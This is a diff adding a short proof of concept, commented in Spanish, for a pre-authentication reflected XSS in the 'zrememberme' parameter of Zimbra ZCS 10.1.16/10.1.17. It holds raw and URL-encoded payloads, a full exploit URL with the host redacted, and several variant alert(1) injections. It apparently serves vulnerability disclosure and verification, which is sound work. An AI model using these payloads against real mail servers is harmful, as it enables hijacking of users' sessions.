@@ -1,0 +1,16 @@
+# PoC — Zimbra ZCS 10.1.16 / 10.1.17 — XSS reflejado en zrememberme (pre-auth)
+
+# Payload crudo (sin codificar)
+zmk9ref5"><zq4><img src=X onerror=alert(1);>
+
+# Payload codificado para URL
+zmk9ref5%22%3E%3Czq4%3E%3Cimg%20src%3DX%20onerror%3Dalert%281%29%3B%3E
+
+# URL completa (host redactado)
+https://correo.zimbra.redacted.com/?loginOp=relogin&loginErrorCode=account.TWO_FACTOR_AUTH_FAILED&zrememberme=zmk9ref5%22%3E%3Czq4%3E%3Cimg%20src%3DX%20onerror%3Dalert%281%29%3B%3E
+
+# Variantes de verificacion
+zmk9ref5"><img src=X onerror=alert(1);>
+zmk9ref5"><svg/onload=alert(1)>
+zmk9ref5" autofocus onfocus="alert(1)
+zmk9ref5"><script>alert(1)</script>
